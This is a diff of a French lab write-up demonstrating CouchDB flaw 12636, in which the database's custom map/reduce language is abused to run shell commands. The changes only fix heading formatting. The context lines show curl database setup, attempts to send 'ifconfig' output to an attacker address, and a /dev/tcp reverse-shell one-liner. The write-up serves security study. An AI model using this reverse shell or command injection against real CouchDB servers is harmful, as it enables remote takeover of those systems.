@@ -83,7 +83,7 @@ On va chercher à mettre en évidence cette faille via 3 modes :
 2) *Script python, avec commande simple "ip" or "ifconfig"*
 3) *Script python avec tentative de shell reverse*
 
-###0) Principe de la   Mise en place d'observateur : 
+### 0) Principe de la   Mise en place d'observateur : 
 -   Mécanisme recherché  
 >   On cherche à détourner une fonctionnalité de *Couchdb*, qui autorise la définition de son propre language pour générer ses fonctions de base de données NoSQL *MAP/REDUCE*.
     Le principe de la faille 12636 est de détourner cette fonctionnalité, pour déclarer des taches "shell", et les executer lors de l'appel à ces fonctions.  
@@ -105,7 +105,7 @@ On va chercher à mettre en évidence cette faille via 3 modes :
     > On observe que le programme Python écoute le port 6080  
     L'adresse locale 0.0.0.0:1420 est bien sur écoute protocole tcp et tcp6  
     le docker contenant "couchDB" écoute sur le port 5984
-###1)   Tentative via ligne de commande *Curl*  
+### 1)   Tentative via ligne de commande *Curl*  
 -    En ligne de commande `CURL -X PUT xxx`  and `CURL -X POST xxx`  
     -   *Creating a new database*  
         `curl -X PUT 'http://127.0.0.1:5984/vultest`  
@@ -123,7 +123,7 @@ On va chercher à mettre en évidence cette faille via 3 modes :
   ![Command_Curl](./images/CaptureEcran_Command_Curl.PNG)    
 Envoyer via une commande shell l'information "ifconfig" sur l'adresse ip/port précisé
 --> On remarque que le commande, n'est pas comprise 
-###2) Tentative script PYTHON avec commande simple
+### 2) Tentative script PYTHON avec commande simple
 -   On lance un terminal depuis code
     ![TerminalPython](./images/Capture7_Python_terminal.PNG)  
 
@@ -141,7 +141,7 @@ On se place dans le repertoire suivant et on lance `code .`
 
 >> On voit que dans la fenetre de commande couchDB, la commande ip est excecutée, heureusement n'est pas transmis à l'IP attaquant
 '
-###3) Tentative script PYTHON avec une cible "reverse shell"
+### 3) Tentative script PYTHON avec une cible "reverse shell"
 Le principe du reserve shell est que l'assaillant est accès directement à une interface shell depuis son poste :
 
 La commande shell suivante sur la machine host : `sh -i >& /dev/tcp/0.0.0.0/1420 0>&1`, 
